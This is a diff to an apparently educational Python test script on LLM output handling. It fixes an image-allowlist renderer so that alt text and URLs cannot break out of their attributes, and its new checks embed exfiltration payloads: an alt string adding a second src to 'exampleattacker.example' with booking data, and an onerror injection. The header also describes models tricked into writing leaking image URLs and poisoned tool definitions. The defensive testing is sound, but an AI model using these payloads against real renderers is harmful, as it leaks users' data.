@@ -20,7 +20,10 @@ image into an <img> tag makes the user's browser send a request, and a
 URL the model was talked into writing can carry data in its query string.
 Part H is the tool definitions themselves: a server's description is read
 by the model, two servers can offer the same tool name, and a definition
-can change after it was approved.
+can change after it was approved. Part I is the image the allowlist
+approves: its alt text or URL can close an attribute and add a second src,
+so both are encoded for the attribute, and the checks read the result with
+an HTML parser rather than a pattern.
 
 OWASP's own framing for Part B, from LLM10:2026 Improper Output Handling:
 "Treat the model as any other user, adopting a zero-trust approach, and
@@ -36,6 +39,7 @@ import base64
 import datetime
 import hashlib
 import html
+import html.parser
 import json
 import re
 import secrets
@@ -259,7 +263,6 @@ def bypasses():
 
 IMAGE_HOSTS = {"img.exampleair.example"}
 MD_IMAGE = re.compile(r"!\[([^\]]*)\]\(([^)\s]+)\)")
-IMG_TAG = re.compile(r"<img\b[^>]*\bsrc=[\"']?([^\"'\s>]+)", re.I)
 
 
 def render_naive(text):
@@ -279,20 +282,64 @@ def image_allowed(url):
 
 
 def render_allowlisted(text, escape=True):
-    """An image loads only from a listed host; any other is shown as text."""
-    if escape:
-        text = html.escape(text, quote=False)
+    """An image loads only from a listed host; any other is shown as text.
 
-    def one(m):
-        if image_allowed(m.group(2)):
-            return '<img alt="%s" src="%s">' % (m.group(1), m.group(2))
-        return "[image not loaded: %s]" % urllib.parse.urlsplit(m.group(2)).hostname
-    return MD_IMAGE.sub(one, text)
+    Two separate jobs. The host check decides whether there is an image at
+    all. Encoding for the attribute decides that the alt text and the URL
+    stay inside their quotes: html.escape with quote=True turns " into
+    &quot;, so text cannot close the attribute and start another one. The
+    text between images is escaped for the element body, as before.
+    """
+    out, last = [], 0
+    for m in MD_IMAGE.finditer(text):
+        before = text[last:m.start()]
+        out.append(html.escape(before, quote=False) if escape else before)
+        alt, url = m.group(1), m.group(2)
+        if image_allowed(url):
+            out.append('<img alt="%s" src="%s">' % (html.escape(alt), html.escape(url)))
+        else:
+            out.append("[image not loaded: %s]"
+                       % html.escape(str(urllib.parse.urlsplit(url).hostname)))
+        last = m.end()
+    rest = text[last:]
+    out.append(html.escape(rest, quote=False) if escape else rest)
+    return "".join(out)
+
+
+class _Images(html.parser.HTMLParser):
+    """Reads <img> tags the way a browser does, not with a pattern."""
+
+    def __init__(self):
+        super().__init__(convert_charrefs=True)
+        self.images = []
+
+    def handle_starttag(self, tag, attrs):
+        if tag == "img":
+            self.images.append(attrs)
+
+    handle_startendtag = handle_starttag
+
+
+def img_attributes(rendered):
+    """Each <img> tag's attributes, in order, as an HTML parser reads them."""
+    reader = _Images()
+    reader.feed(rendered)
+    reader.close()
+    return reader.images
 
 
 def fetched_on_render(rendered):
-    """What a browser requests by itself when it displays this HTML: images."""
-    return [html.unescape(u) for u in IMG_TAG.findall(rendered)]
+    """What a browser requests by itself when it displays this HTML: images.
+
+    An attribute given twice is a parse error, and the HTML standard keeps
+    the first one, so the first src is the one the browser fetches.
+    """
+    fetched = []
+    for attrs in img_attributes(rendered):
+        src = [value for name, value in attrs if name == "src"]
+        if src:
+            fetched.append(src[0])
+    return fetched
 
 
 # ------------------------------ Part H: the tool definitions the model reads
@@ -695,7 +742,31 @@ def main():
     check("  bookings alone", "allowed",
           session_allowed({"bookings": SERVERS["bookings"]}))
 
-    failures = [r for r in RESULTS if r[2] != r[1]]
+
+    print()
+    print("Part I: an approved image can still carry an attribute of its own.")
+    alt_break = ('![x" src="https://exampleattacker.example/p.png?d=%s]'
+                 '(https://img.exampleair.example/a.png)' % booking)
+    shown = render_allowlisted(alt_break)
+    check("alt text that closes its quote, browser requests",
+          "['https://img.exampleair.example/a.png']", str(fetched_on_render(shown)))
+    check("  attributes on the img tag", "['alt', 'src']",
+          str([name for name, _ in img_attributes(shown)[0]]))
+    check("  the alt text, read back by the parser",
+          'x" src="https://exampleattacker.example/p.png?d=%s' % booking,
+          dict(img_attributes(shown)[0])["alt"])
+    url_break = '![logo](https://img.exampleair.example/a.png?v="onerror="leak)'
+    shown = render_allowlisted(url_break)
+    check("a listed-host URL with a quote in it, attributes", "['alt', 'src']",
+          str([name for name, _ in img_attributes(shown)[0]]))
+    check("  the src, read back by the parser",
+          'https://img.exampleair.example/a.png?v="onerror="leak',
+          dict(img_attributes(shown)[0])["src"])
+    check("  the ordinary logo still loads",
+          "['https://img.exampleair.example/logo.png']",
+          str(fetched_on_render(render_allowlisted(logo))))
+
+    failures =[r for r in RESULTS if r[2] != r[1]]
     print()
     if failures:
         print("%d check(s) did not match the expected outcome:" % len(failures))
